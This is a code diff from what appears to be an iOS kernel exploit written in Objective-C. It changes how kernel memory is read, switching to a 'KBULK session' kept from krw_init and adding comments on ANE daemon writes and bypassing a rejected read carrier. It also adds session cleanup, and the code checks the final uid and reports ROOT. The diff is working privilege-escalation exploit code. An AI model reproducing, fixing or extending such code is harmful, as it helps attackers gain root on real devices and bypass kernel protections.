@@ -1481,10 +1481,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         (unsigned long long)info.kernelSlide,
         (unsigned long long)info.capabilities);
 
-    // v65: NO bulk session — use kread64 (cleanRead) directly.
-    // KBULK session 2 freeze is broken (retargets return stale cpu_load_info).
-    // kread64 works perfectly (~3s per read) and needs no KBULK.
-    [self append:@"INTEGRAL using kread64 (no KBULK session)"];
+    // v68: use the KBULK session that krw_init kept alive.
+    // Session 1 reads cost 0 ANE ops (retargets cost 1 daemon write64_max).
+    // kread64 fails post-rotation because the READ carrier is rejected and
+    // the client is exhausted (ANE code=6).  KBULK bypasses both problems.
+    [self append:@"INTEGRAL using KBULK session (kept from init)"];
 
     // v63: Try allproc (DATA segment, readable) instead of kernelBase
     // (TEXT segment, possibly XO under SPTM).
@@ -1510,6 +1511,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                      allprocVal < 0xfffffffffffffffeULL;
     if (!magicOk && !allprocOk) {
         [self append:@"INTEGRAL FATAL neither kernel magic nor allproc valid"];
+        krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
     }
     if (!magicOk && allprocOk) {
@@ -2051,6 +2053,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"=== FINAL uid=%u euid=%u gid=%u ROOT=%d ===",
         finalUID, finalEUID, finalGID, finalUID == 0 ? 1 : 0]];
+
+    // v68: end the KBULK session kept alive from krw_init.
+    krw_kread_bulk_session_end();
 
     return finalUID == 0 ? KRWStatusOK : KRWStatusVerificationFailed;
 }
